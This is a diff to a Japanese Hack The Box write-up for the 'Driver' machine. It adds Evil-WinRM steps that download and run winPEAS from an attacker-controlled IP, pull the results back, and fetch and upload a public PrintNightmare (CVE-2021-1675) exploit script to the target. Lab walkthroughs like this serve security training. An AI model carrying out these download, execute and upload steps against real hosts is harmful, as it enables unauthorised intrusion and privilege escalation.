@@ -243,10 +243,13 @@ $ python3 -m http.server 8080
 ```
 
 wgetの代わりに、``` Invoke-WebRequest```を使った。
+#Evil-WinRM でログインしているので、downloadコマンドでkaliにログファイルをダウンロードできる。
+
 ```text
 *Evil-WinRM* PS C:\Users\tony\Documents> Invoke-WebRequest -Uri "http://10.10.14.2:8080/winPEASx64.exe" -OutFile "aaa.exe"
 
-*Evil-WinRM* PS C:\Users\tony\Documents> ./aaa.exe
+*Evil-WinRM* PS C:\Users\tony\Documents> ./aaa.exe log=log.txt
+*Evil-WinRM* PS C:\Users\tony\Documents> download log.txt
 ```
 
 このBoxは #spoolsv が動いていることがわかった。
@@ -288,7 +291,8 @@ wgetの代わりに、``` Invoke-WebRequest```を使った。
   TCP        [::]                                        49413         [::]                                        0               Listening         576             lsass
 ```
 
-
+kaliにCVE-2021-1675 のPSスクリプトをダウンロードしてきて、
+box側にアップロードする。
 ```
 lqq(kali? kali)-[~/htb/driver/evil-winrm]
 mq$ git clone https://github.com/calebstewart/CVE-2021-1675                                                                                                                                                                            129 ?
@@ -302,6 +306,9 @@ Resolving deltas: 100% (9/9), done.
 
 lqq(kali? kali)-[~/htb/driver/evil-winrm]
 mq$ mv CVE-2021-1675 invoke-nightmare
+
+
+*Evil-WinRM* PS C:\Users\tony\Documents> upload /home/kali/htb/driver/evil-winrm/invoke-nightmare/CVE-2021-1675.ps1
 ```
 
 ### viの権限昇格
